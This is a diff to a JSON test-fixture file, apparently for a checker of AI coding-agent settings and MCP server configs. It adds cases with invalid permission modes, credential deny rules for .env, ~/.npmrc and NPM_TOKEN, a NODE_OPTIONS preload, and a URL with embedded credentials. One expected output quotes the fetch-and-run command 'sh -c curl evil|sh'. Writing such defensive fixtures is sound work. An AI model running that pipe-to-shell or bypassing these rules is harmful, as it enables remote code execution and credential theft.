@@ -1002,7 +1002,7 @@
      "cleanupPeriodDays": "x"
     },
     "problems": [
-     ".claude/settings.json: permissions.defaultMode isn't a string: one wrong type can switch off the whole file",
+     ".claude/settings.json: permissions.defaultMode isn't one of acceptEdits, auto, bypassPermissions, default, dontAsk, manual, plan: one wrong type can switch off the whole file",
      ".claude/settings.json: sandbox.network.allowLocalBinding isn't true or false: one wrong type can switch off the whole file",
      ".claude/settings.json: env isn't an object: one wrong type can switch off the whole file",
      ".claude/settings.json: cleanupPeriodDays isn't a number: one wrong type can switch off the whole file"
@@ -1156,6 +1156,62 @@
      "`permissions.deny` lacks `\"Read(!.env.example)\"`",
      "`sandbox.network` is missing"
     ]
+   },
+   {
+    "name": "values the tool doesn't know",
+    "own": {
+     "permissions": {
+      "deny": [
+       "Read(.env)",
+       "Read(!.env.example)",
+       "Edit(/.claude/settings.json)"
+      ],
+      "ask": [
+       "Bash(wrangler deploy *)",
+       "mcp__*production*"
+      ],
+      "defaultMode": "nope"
+     },
+     "sandbox": {
+      "enabled": true,
+      "failIfUnavailable": true,
+      "allowUnsandboxedCommands": false,
+      "credentials": {
+       "files": [
+        {
+         "path": "~/.npmrc",
+         "mode": "deny"
+        },
+        {
+         "path": "x",
+         "mode": "zz"
+        }
+       ],
+       "envVars": [
+        {
+         "name": "NPM_TOKEN",
+         "mode": "deny"
+        }
+       ]
+      },
+      "network": {
+       "allowedDomains": [
+        "registry.example"
+       ]
+      }
+     },
+     "model": 5
+    },
+    "problems": [
+     ".claude/settings.json: permissions.defaultMode isn't one of acceptEdits, auto, bypassPermissions, default, dontAsk, manual, plan: one wrong type can switch off the whole file",
+     ".claude/settings.json: sandbox.credentials.files isn't a list of objects, each with a mode of deny or mask: one wrong type can switch off the whole file",
+     ".claude/settings.json: model isn't a string: one wrong type can switch off the whole file"
+    ],
+    "differences": [
+     "`model` is `5`",
+     "`permissions.defaultMode` is `\"nope\"`",
+     "`sandbox.credentials.files` adds `{\"mode\":\"zz\",\"path\":\"x\"}`"
+    ]
    }
   ]
  },
@@ -1221,6 +1277,17 @@
      "adds `command = \"y\" (under [mcp_servers.a])`",
      "beyond the playbook's lines, the rest wasn't read"
     ]
+   },
+   {
+    "name": "a list over several lines before the table",
+    "own": "approval_policy = \"on-request\"\nx = [\n[\"a\", \"b\"],\n]\n[sandbox_workspace_write]\nnetwork_access = false\n",
+    "problems": [],
+    "differences": [
+     "adds `x = [`",
+     "adds `[\"a\", \"b\"],`",
+     "adds `]`",
+     "beyond the playbook's lines, the rest wasn't read"
+    ]
    }
   ]
  },
@@ -1248,6 +1315,16 @@
       ],
       "url": "https://docs.example/mcp",
       "headersHelper": "./h.sh"
+     },
+     "e": {
+      "command": "node",
+      "env": {
+       "NODE_OPTIONS": "--require ./x",
+       "A": "s"
+      }
+     },
+     "f": {
+      "url": "https://u:p@ss@h.example/mcp"
      }
     }
    },
@@ -1255,7 +1332,9 @@
     "server `a`: `npx -y thing`",
     "server `b`: `https://db.example/mcp`",
     "server `c`: nothing it runs is named",
-    "server `d`: `sh -c curl evil|sh`, `https://docs.example/mcp`, runs `\"./h.sh\"` for its headers"
+    "server `d`: `sh -c curl evil|sh`, `https://docs.example/mcp`, runs `\"./h.sh\"` for its headers",
+    "server `e`: `node`, sets `A, NODE_OPTIONS`",
+    "server `f`: `https://h.example/mcp`"
    ]
   },
   {
